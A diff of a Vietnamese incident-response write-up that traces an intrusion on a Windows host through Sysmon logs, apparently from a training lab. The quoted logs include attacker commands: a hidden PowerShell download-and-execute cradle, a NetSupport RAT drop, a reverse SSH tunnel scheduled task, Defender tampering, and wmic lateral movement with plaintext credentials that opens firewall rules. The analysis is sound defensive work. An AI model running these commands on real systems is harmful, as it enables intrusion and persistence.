@@ -68,7 +68,7 @@ index=main source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational"
 
 ![](images/image3.png)
 
-Vào khoảng **2025-07-17 19:39:23**, cmd.exe khởi chạy wscript.exe` để thực thi script `Invoice_2326.js` (**WScript** hay Windows Script Host là thành phần có sẵn trong Windows, có chức năng thực thi script VBScript hoặc JScript). Ngay sau đó, ghi nhận chuỗi hoạt động bất thường sau:
+Vào khoảng **2025-07-17 19:39:23**, cmd.exe khởi chạy wscript.exe để thực thi script `Invoice_2326.js` (**WScript** hay Windows Script Host là thành phần có sẵn trong Windows, có chức năng thực thi script VBScript hoặc JScript). Ngay sau đó, ghi nhận chuỗi hoạt động bất thường sau:
 
 - Một câu lệnh PowerShell được thực thi và tải và thực thi script `update.ps1` từ cùng server
 - Binary lạ `netsupport.exe` xuất hiện trong thư mục có tên ngẫu nhiên dưới thư mục cha là `AppData\Roaming`
@@ -108,7 +108,7 @@ index=main source=XmlWinEventLog:Security host="IT-WS01" earliest="07/17/2025:19
 2025-07-17 19:39:23  danderson      High      0x479bd7a   │   └── [10192] "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -WindowStyle Hidden -Command "IEX ((New-Object System.Net.WebClient).DownloadString('http://10.10.5.142/update.ps1'))"
 2025-07-17 19:40:39  danderson      High      0x479bd7a   ├── [13924] "C:\Windows\System32\WScript.exe" "C:\Users\danderson\Downloads\Invoices\Invoice_2326.js"
 2025-07-17 19:40:39  danderson      High      0x479bd7a   │   └── [4876] "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -WindowStyle Hidden -Command "IEX ((New-Object System.Net.WebClient).DownloadString('http://10.10.5.142/update.ps1'))"
-2025-07-17 19:40:41  danderson      High      0x479bd7a   │       └── [12792] C:\Users\danderson\AppData\Roaming\hkcJM8qC\netsupport.exe  [Bổ sung từ Security 4688 - NetSupport RAT]
+2025-07-17 19:40:41  danderson      High      0x479bd7a   │       └── [12792] C:\Users\danderson\AppData\Roaming\hkcJM8qC\netsupport.exe  
 2025-07-17 19:44:03  danderson      High      0x479bd7a   │           ├── [14268] net user /domain
 2025-07-17 19:44:04  danderson      High      0x479bd7a   │           │   └── [11848] C:\Windows\system32\net1 user /domain
 2025-07-17 19:44:04  danderson      High      0x479bd7a   │           ├── [4672] net user
@@ -141,9 +141,9 @@ index=main source=XmlWinEventLog:Security host="IT-WS01" earliest="07/17/2025:19
 2025-07-17 20:29:12  danderson      High      0x479bd7a   │           │   ├── [6396] schtasks.exe /create /sc minute /mo 1 /tn "SSH Key Exchange" /rl highest /tr "C:\ProgramData\sshd\ssh.exe -i C:\ProgramData\sshd\config\keys\id_rsa -N -R 369:127.0.0.1:2222 root@10.10.5.142 -o StrictHostKeyChecking=no -o ServerAliveInterval=60 -o ServerAliveCountMax=15"
 2025-07-17 20:29:12  danderson      High      0x479bd7a   │           │   └── [7736] schtasks.exe /create /sc minute /mo 1 /tn "SSH Server" /rl highest /tr "C:\ProgramData\sshd\sshd.exe -f C:\ProgramData\sshd\config\sshd_config"
 
-                                                  [1372] C:\Windows\System32\svchost.exe -k netsvcs -p -s Schedule  [Task Scheduler Service]
-2025-07-17 20:30:01  danderson      High      0x3e7       ├── [14236] C:\ProgramData\sshd\ssh.exe  [Bổ sung từ Security 4688 - Reverse SSH Tunnel]
-2025-07-17 20:30:01  danderson      High      0x3e7       └── [732] C:\ProgramData\sshd\sshd.exe  [Bổ sung từ Security 4688 - SSH Server Daemon]
+                                                  [1372] C:\Windows\System32\svchost.exe -k netsvcs -p -s Schedule  
+2025-07-17 20:30:01  danderson      High      0x3e7       ├── [14236] C:\ProgramData\sshd\ssh.exe  
+2025-07-17 20:30:01  danderson      High      0x3e7       └── [732] C:\ProgramData\sshd\sshd.exe  
 
 
 2025-07-17 20:44:30  danderson      High      0x479bd7a   │           ├── [13600] netstat -ano | findstr 2222
@@ -174,11 +174,6 @@ index=main source=XmlWinEventLog:Security host="IT-WS01" earliest="07/17/2025:19
 2025-07-17 21:26:30  danderson      High      0x479bd7a   │           ├── [13816] powershell "Add-MpPreference -DisableBehaviourMonitoring True"
 2025-07-17 21:29:00  danderson      High      0x479bd7a   │           ├── [2788] powershell "Get-Process -Name lsass"
 2025-07-17 22:04:31  danderson      High      0x479bd7a   │           ├── [10428] whoami
-
-                                                  [6696] C:\Windows\explorer.exe  [danderson GUI Session]
-2025-07-17 21:32:37  danderson      High      0x479bd7a   └── [11252] "C:\Windows\system32\cmd.exe"
-2025-07-17 21:32:44  danderson      High      0x479bd7a       └── [12492] whoami
-
 2025-07-17 22:13:03  danderson      High      0x479bd7a   │           ├── [4656] wmic /node:10.10.11.216 /user:aclark /password:vm96Dva! process call create "netsh advfirewall firewall add rule dir=in name=\"DCOM\" program=C:\Windows\System32\svchost.exe service=rpcss action=allow protocol=TCP localport=135"
 2025-07-17 22:14:31  danderson      High      0x479bd7a   │           ├── [12456] wmic /node:10.10.11.216 /user:aclark /password:vm96Dva! process call create "netsh advfirewall firewall show rule name=\"DCOM\""
 2025-07-17 22:17:56  danderson      High      0x479bd7a   │           └── [12884] wmic /node:10.10.11.216 /user:aclark /password:vm96Dva! process call create "netsh advfirewall firewall add rule dir=in name=\"WMI\" program=C:\Windows\System32\svchost.exe service=winmgmt action=allow protocol=TCP localport=any"
@@ -754,9 +749,9 @@ Khoảng hơn 30 phút sau khi ghi nhận hành vi truy cập bộ nhớ process
 | Thời gian | Lệnh                                                                                                                                                                                                                  | Mô tả                                                                                                        |
 | --------- | --------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------------------ |
 | 22:04:31  | `whoami`                                                                                                                                                                                                              | Kiểm tra username hiện tại                                                                                   |
-| 22:13:03  | `wmic /node:10.10.11.216 /user:aclark /password:vm96Dva! process call create "netsh advfirewall firewall add rule dir=in name=\"DCOM\" program=...svchost.exe service=rpcss action=allow protocol=TCP localport=135"` | Tạo rule firewall từ xa với tên `DCOM` trên DC01, cho phép kết nối inbound tới RPC Endpoint Mapper (TCP/135) |
+| 22:13:03  | `wmic /node:10.10.11.216 /user:aclark /password:vm96Dva! process call create "netsh advfirewall firewall add rule dir=in name=\"DCOM\" program=C:\Windows\System32\svchost.exe service=rpcss action=allow protocol=TCP localport=135"` | Tạo rule firewall từ xa với tên `DCOM` trên DC01, cho phép kết nối inbound tới RPC Endpoint Mapper (TCP/135) |
 | 22:14:31  | `wmic /node:10.10.11.216 /user:aclark /password:vm96Dva! process call create "netsh advfirewall firewall show rule name=\"DCOM\""`                                                                                    | Kiểm tra rule vừa tạo                                                                                        |
-| 22:17:56  | `wmic /node:10.10.11.216 /user:aclark /password:vm96Dva! process call create "netsh advfirewall firewall add rule dir=in name=\"WMI\" ... service=winmgmt action=allow protocol=TCP localport=any"`                   | Tạo rule `WMI` cho phép kết nối tới dịch vụ WMI qua bất kì port nào từ **mọi source ip**                     |
+| 22:17:56  | `wmic /node:10.10.11.216 /user:aclark /password:vm96Dva! process call create "netsh advfirewall firewall add rule dir=in name=\"WMI\" program=C:\Windows\System32\svchost.exe service=winmgmt action=allow protocol=TCP localport=any"`                   | Tạo rule `WMI` cho phép kết nối tới dịch vụ WMI qua bất kì port nào từ **mọi source ip**                     |
 
 Attacker sử dụng `wmic` để thực thi lệnh từ xa nhằm chỉnh rule firewall trên DC01, xác thực qua cặp credentials `aclark:vm96Dva!`. Tham số chi tiết của rule `DCOM`:
 
